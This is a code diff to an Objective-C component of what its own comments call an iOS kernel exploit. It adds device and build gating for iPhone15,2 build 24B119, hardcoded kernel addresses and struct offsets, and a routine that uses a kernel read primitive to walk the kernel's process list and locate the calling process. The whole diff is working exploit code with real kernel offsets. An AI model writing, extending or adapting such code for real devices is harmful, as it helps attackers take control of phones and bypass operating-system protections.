@@ -1,9 +1,18 @@
 #import "rc_compat.h"
 
+#import <strings.h>
+#import <sys/sysctl.h>
+
 // 24B156 static address of allproc (kernel __DATA).  Runtime address is
 // static + slide.  Obtained from the XPF-resolved symbol table on device:
 // runtime 0xfffffff050758200 - slide 0x45a98000 = 0xfffffff00acc0200.
 #define RC_ALLPROC_STATIC 0xfffffff00acc0200ULL
+
+// iPhone15,2 / 24B119 static kernproc pointer slot (verified live by the
+// KERNEL PEEK and REMOTE CALL PREFLIGHT runs).  kernproc.p_list.le_prev
+// walks backwards through allproc; no static allproc address is known for
+// 24B119.
+#define RC_KERNPROC_SLOT_24B119 0xfffffff007c6f380ULL
 
 // 39-bit kernel VA canonicalization used across the exploit (data-PAC bits
 // live above bit 38).
@@ -19,11 +28,37 @@ static BOOL RCKernelPtr(uint64_t v)
     return top >= 0xffffffc0 && top <= 0xfffffff0;
 }
 
+// Exact-build gate for the iPhone15,2 / iOS 27.2 (24B119) layout.  The Demo
+// binary is built once for every target, so each 24B119-specific constant in
+// this file and in remotecall.m is selected at runtime from here.
+BOOL rc_target_is_24b119(void)
+{
+    static int is119 = -1;
+    if (is119 < 0) {
+        char machine[32] = {0};
+        char build[32] = {0};
+        size_t sz = sizeof(machine);
+        BOOL ok = NO;
+        if (sysctlbyname("hw.machine", machine, &sz, NULL, 0) == 0) {
+            sz = sizeof(build);
+            if (sysctlbyname("kern.osversion", build, &sz, NULL, 0) == 0) {
+                ok = strcasecmp(machine, "iPhone15,2") == 0 &&
+                     strcasecmp(build, "24B119") == 0;
+            }
+        }
+        is119 = ok ? 1 : 0;
+    }
+    return is119 == 1;
+}
+
 void rc_compat_init(uint64_t slide)
 {
     memset(&gSystemInfo, 0, sizeof(gSystemInfo));
     gSystemInfo.kernelConstant.slide = slide;
-    gSystemInfo.kernelSymbol.allproc = RC_ALLPROC_STATIC;
+    // 24B119 does not expose a static allproc symbol; proc_self() falls back
+    // to the kernproc le_prev backwalk when this is 0.
+    gSystemInfo.kernelSymbol.allproc =
+        rc_target_is_24b119() ? 0 : RC_ALLPROC_STATIC;
 
     // struct proc (24B156; task = proc + sizeof(proc) since iOS 16)
     gSystemInfo.kernelStruct.proc.pid = 0x60;
@@ -33,7 +68,9 @@ void rc_compat_init(uint64_t slide)
     gSystemInfo.kernelStruct.task.itk_space = 0x310;
     gSystemInfo.kernelStruct.task.map = 0x28;
     gSystemInfo.kernelStruct.task.threads = 0x50;
-    gSystemInfo.kernelStruct.task.exc_guard = 0x5ec;
+    // 24B119: guard delivery loop cas w12,w10,[task,#0x614] (MP_DELIVER).
+    gSystemInfo.kernelStruct.task.exc_guard =
+        rc_target_is_24b119() ? 0x614 : 0x5ec;
 
     // struct _vm_map / pmap
     gSystemInfo.kernelStruct.vm_map.pmap = 0x58;
@@ -120,13 +157,80 @@ uint64_t proc_task(uint64_t proc)
 // Our own proc is near the HEAD of allproc (LIST_INSERT_HEAD), so this walk is
 // short.  A single 8-byte-aligned read covers p_list.le_next (0x0) and p_pid
 // (0x60); retries absorb transient carrier failures.
+static BOOL RCReadChecked64(uint64_t va, uint64_t *out)
+{
+    uint64_t v = 0;
+    if (krw_kreadbuf(va, &v, 8) != 0) return NO;
+    *out = v;
+    return YES;
+}
+
+static BOOL RCReadChecked32(uint64_t va, uint32_t *out)
+{
+    uint32_t v = 0;
+    if (krw_kreadbuf(va, &v, 4) != 0) return NO;
+    *out = v;
+    return YES;
+}
+
+static uint64_t RCCanon(uint64_t v)
+{
+    return (v & RC_KPTR_MASK) | RC_KPTR_HIGH;
+}
+
+// 24B119: kernproc is a pointer in a static slot.  Returns the canonical
+// pointer, or 0 when the slot cannot be read or the build is not 24B119.
+uint64_t rc_kernproc(void)
+{
+    if (!rc_target_is_24b119()) return 0;
+    uint64_t raw = 0;
+    uint64_t slot = RC_KERNPROC_SLOT_24B119 +
+        gSystemInfo.kernelConstant.slide;
+    if (!RCReadChecked64(slot, &raw)) {
+        NSLog(@"[rc] kernproc slot %#llx read failed", slot);
+        return 0;
+    }
+    uint64_t p = RCCanon(raw);
+    return RCKernelPtr(p) ? p : 0;
+}
+
 uint64_t proc_self(void)
 {
     static uint64_t cached = 0;
     if (cached) return cached;
+    uint32_t want = (uint32_t)getpid();
+    if (rc_target_is_24b119()) {
+        // No static allproc on 24B119.  Walk kernproc's p_list.le_prev chain
+        // backwards (launchd is NOT the list head; its le_prev is just the
+        // previous proc, and the last proc's le_prev is &allproc.lh_first).
+        // Every read is status-checked and every pointer canonicalized before
+        // dereference: an unchecked read can return garbage on a transient
+        // KRW failure, and dereferencing that pointer faults in the kernel.
+        uint64_t kp = rc_kernproc();
+        if (!kp) return 0;
+        uint32_t kpPid = 0;
+        if (!RCReadChecked32(kp + 0x60, &kpPid) || kpPid != 0) return 0;
+        uint64_t cur = kp;
+        for (int i = 0; i < 4096; i++) {
+            uint64_t prevRaw = 0, nextRaw = 0;
+            if (!RCReadChecked64(cur + 8, &prevRaw)) return 0;
+            uint64_t prev = RCCanon(prevRaw);
+            if (!RCKernelPtr(prev)) return 0;
+            if (!RCReadChecked64(prev, &nextRaw)) return 0;
+            if (RCCanon(nextRaw) != cur) return 0;
+            uint32_t pid = 0;
+            if (!RCReadChecked32(prev + 0x60, &pid)) return 0;
+            if (pid == want) {
+                cached = prev;
+                return cached;
+            }
+            if (pid == 0 || pid > 200000) return 0;  // allproc head, not a proc
+            cur = prev;
+        }
+        return 0;
+    }
     uint64_t allproc = ksymbol(allproc);
     if (!allproc) return 0;
-    uint32_t want = (uint32_t)getpid();
     uint64_t cur = kread_ptr(allproc);
     for (int i = 0; cur && i < 4096; i++) {
         uint8_t buf[0x68];
